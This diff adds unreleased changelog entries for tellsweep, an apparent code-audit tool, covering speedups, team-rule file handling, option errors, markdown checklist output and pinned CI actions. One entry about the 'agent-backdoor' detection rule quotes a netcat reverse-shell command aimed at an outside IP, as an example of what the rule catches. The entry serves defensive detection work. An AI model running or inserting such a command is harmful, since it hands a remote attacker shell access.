@@ -10,6 +10,24 @@ release's (scripts/sync-version.mjs).
 
 ## Unreleased
 
+- Faster: rules that are off (the security and compliance rules by default, everything outside a `--preset`) are no
+  longer run and their findings thrown away, the Tailwind and JSX checks are skipped when no site rule is on,
+  `placeholder-value` checks a string's value before reading the text around it, and the security rules share one
+  comment-free copy of each file, built in one pass. tellsweep's own repository: about 1.0 s to 0.35 s; the
+  corpus check (`node bench/corpus.mjs --check`, with `audit --compliance` on 13 apps): 214 s to 44 s. Findings are
+  the same: the corpus, AI sample, MalSkills and aeon numbers did not move.
+- `--rules`: a team rule now reads file types and dotfiles that no built-in rule reads (`.proto`, `.graphql`, a
+  `.teamrc`); they were dropped before any rule saw them. A team rule with `untracks` is untracked by `--fix` too.
+- An option that takes a value, last on the line with nothing after it (`tellsweep . --fail-on`), exits 2. It used to
+  fall back to the default and pass.
+- `tellsweep audit --format markdown` prints the checklist (and the `--compliance` and `--readiness` sheets) after the
+  findings, in a text block. JSON, SARIF, JUnit and annotations stay as they were and say on stderr that the sheet
+  was left out; before, it went missing with no word.
+- `agent-backdoor`: a comment after the command (`nc -e /bin/sh 1.2.3.4 4444 # never`) no longer makes the line
+  read as documentation. A line that is a comment, or that says "never" before the command, still passes.
+- `tellsweep init` and examples/tellsweep.yml pin actions/checkout v7.0.1 and actions/setup-node v7.2.0, the same
+  commits tellsweep's own CI uses. The Action's `preset` input and the config comment list `compliance`.
+
 ## [0.31.0](https://github.com/RunTimeAdmin/tellsweep/releases/tag/v0.31.0) - 2026-12-18
 
 - `chat-signoff` and `prose-ai-phrases` no longer flag a line an agent is told to say when the quote wraps onto
